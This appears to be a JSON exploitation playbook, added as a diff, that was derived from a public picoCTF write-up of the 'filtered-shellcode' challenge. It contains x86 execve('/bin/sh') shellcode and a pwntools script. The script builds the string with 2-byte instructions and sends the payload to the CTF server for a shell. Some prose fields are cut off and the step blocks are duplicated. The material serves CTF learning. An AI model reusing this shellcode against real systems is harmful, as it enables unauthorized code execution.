@@ -1,0 +1,163 @@
+{
+  "id": "apoirrier-ctfs-writeups-filtered-shellcode-ead3ecd",
+  "technique_id": "TECH-AE768D952E83BF89",
+  "name": "filtered-shellcode",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    ".NET"
+  ],
+  "description": "We are given the executable running on the server. By decompiling it with Ghidra, we can see that the main function asks us for code to run (a maximum of 1000 bytes) then pass it to the execute function: I have renamed some variables for a better understanding. Basically, our shellcode is copied into the auStack44 variable except that every 2 bytes, 2 other bytes with value 0x90 are added. It corresponds to the nop instruction, so it does nothing except cutting our shellcode in series of 2 bytes. It means we need to write a shellcode with instructions at most 2 bytes long.",
+  "concept": "Reproduce the documented solution for filtered-shellcode and recover the flag.",
+  "objective": "Reproduce the documented solution for filtered-shellcode and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Shellcode basics",
+    "Solution"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "apoirrier/CTFs-writeups",
+    "url": "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/PicoCTF/Pwn/filtered-shellcode.md",
+    "author": "apoirrier",
+    "license": "not stated",
+    "path": "PicoCTF/Pwn/filtered-shellcode.md",
+    "commit": "ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc",
+    "retrieved_at": "2026-11-23T21:43:57.181916+00:00",
+    "content_sha256": "4265be3a65c1aee1d45197455237a4e090579bca5af29f907a37c8d46e67f979",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "b0d5ed269ae8f45bcfffdd3f4b1ef25c93ca71eb0a25eee60c935082e292e978",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/PicoCTF/Pwn/filtered-shellcode.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/PicoCTF/Pwn/filtered-shellcode.md"
+  ],
+  "source_repository": "apoirrier/CTFs-writeups",
+  "author": "apoirrier",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:57.182105+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "filtered-shellcode",
+      "shellcode",
+      "picoCTF"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "shellcode-basics",
+      "phase": "exploitation",
+      "title": "Shellcode basics",
+      "action": "Before writing a shellcode with only 2 bytes instructions, we want to understand how a shellcode is created. There are a lot of tutorials on the web, for instance this one. To summarize, the objective is to call execve(\"/bin/sh\", NULL, NULL). To do so, there are several steps: put the \"/bin/sh\" string on the stack, so that esp points to it; put the arguments in the correct registers (in our case, the pointer to \"/bin/sh\" in ebx, and setting ecx and edx to 0); call the syscall corresponding to ex\n\nDocumented artifact:\n; Push //bin/sh on stack (one more slash to avoid null byte)\nxor eax, eax\npush eax\npush `n/sh`\npush `//bi`\n\n; Set parameters\nmov ebx, esp\nxor ecx, ecx\nxor edx, edx\n\n; call execve\nmov al, 11\nint 0x80\n\n; exit\nmov al, 1\nxor ebx, ebx\nint 0x80",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "With this shellcode, almost all instructions are at most two-bytes long. The only problem are pushing //bin/sh on the stack. Well for this I have a simple solution: I build the string in registers and push it on the stack. Concretely, given eax initialised to 0, I add to al the first byte of my target. Then I multiply eax by 16 and by 16 again, so the first value is now on the second byte of eax. Note also that I added some nop dummy instructions when an instruction is only 1 byte long so I alwa",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nshellcode = \"\"\"\n/* Set registers to 0 */\nxor eax, eax\nxor ebx, ebx\nxor ecx, ecx\nxor edx, edx\n\n/* Build the stack with //bin/sh */\nmov bl, 16 /* This register will hold the value 16 for shifting bytes */\n/* First null bytes */\npush ecx\nnop\n/* Then n/sh (ie bytes 110, 47, 115, 104) */\nmov al, 104\nmul ebx\nmul ebx\nmov al, 115\nmul ebx\nmul ebx\nmov al, 47\nmul ebx\nmul ebx\nmov al, 110\npush eax\nnop\n\n/* Then //bi (ie bytes 47, 47, 98, 105) */\nxor eax, eax\nmov al, 105\nmul ebx\nmul ebx\nmov al, 98\nmul ebx\nmul ebx\nmov al, 47\nmul ebx\nmul ebx\nmov al, 47\npush eax\nnop\n\n/* syscall */\nxor eax, eax\nmov al, 11\nmov ebx, esp\nint 0x80\n\n/* exit */\nmov al,1\nxor ebx, ebx\nint 0x80\n\"\"\"\n\nprint(asm(shellcode))\n\nwith open(\"out\", \"wb\") as f:\n    f.write(asm(shellcode))\n\nsh = remote(\"mercury.picoctf.net\", 37853)\nsh.recvuntil(b\"run:\")\nsh.sendline(asm(shellcode))\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "shellcode-basics",
+      "phase": "exploitation",
+      "title": "Shellcode basics",
+      "action": "Before writing a shellcode with only 2 bytes instructions, we want to understand how a shellcode is created. There are a lot of tutorials on the web, for instance this one. To summarize, the objective is to call execve(\"/bin/sh\", NULL, NULL). To do so, there are several steps: put the \"/bin/sh\" string on the stack, so that esp points to it; put the arguments in the correct registers (in our case, the pointer to \"/bin/sh\" in ebx, and setting ecx and edx to 0); call the syscall corresponding to ex\n\nDocumented artifact:\n; Push //bin/sh on stack (one more slash to avoid null byte)\nxor eax, eax\npush eax\npush `n/sh`\npush `//bi`\n\n; Set parameters\nmov ebx, esp\nxor ecx, ecx\nxor edx, edx\n\n; call execve\nmov al, 11\nint 0x80\n\n; exit\nmov al, 1\nxor ebx, ebx\nint 0x80",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "With this shellcode, almost all instructions are at most two-bytes long. The only problem are pushing //bin/sh on the stack. Well for this I have a simple solution: I build the string in registers and push it on the stack. Concretely, given eax initialised to 0, I add to al the first byte of my target. Then I multiply eax by 16 and by 16 again, so the first value is now on the second byte of eax. Note also that I added some nop dummy instructions when an instruction is only 1 byte long so I alwa",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nshellcode = \"\"\"\n/* Set registers to 0 */\nxor eax, eax\nxor ebx, ebx\nxor ecx, ecx\nxor edx, edx\n\n/* Build the stack with //bin/sh */\nmov bl, 16 /* This register will hold the value 16 for shifting bytes */\n/* First null bytes */\npush ecx\nnop\n/* Then n/sh (ie bytes 110, 47, 115, 104) */\nmov al, 104\nmul ebx\nmul ebx\nmov al, 115\nmul ebx\nmul ebx\nmov al, 47\nmul ebx\nmul ebx\nmov al, 110\npush eax\nnop\n\n/* Then //bi (ie bytes 47, 47, 98, 105) */\nxor eax, eax\nmov al, 105\nmul ebx\nmul ebx\nmov al, 98\nmul ebx\nmul ebx\nmov al, 47\nmul ebx\nmul ebx\nmov al, 47\npush eax\nnop\n\n/* syscall */\nxor eax, eax\nmov al, 11\nmov ebx, esp\nint 0x80\n\n/* exit */\nmov al,1\nxor ebx, ebx\nint 0x80\n\"\"\"\n\nprint(asm(shellcode))\n\nwith open(\"out\", \"wb\") as f:\n    f.write(asm(shellcode))\n\nsh = remote(\"mercury.picoctf.net\", 37853)\nsh.recvuntil(b\"run:\")\nsh.sendline(asm(shellcode))\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:57.192701+00:00",
+  "updated_at": "2026-11-26T14:18:04.446713+00:00"
+}
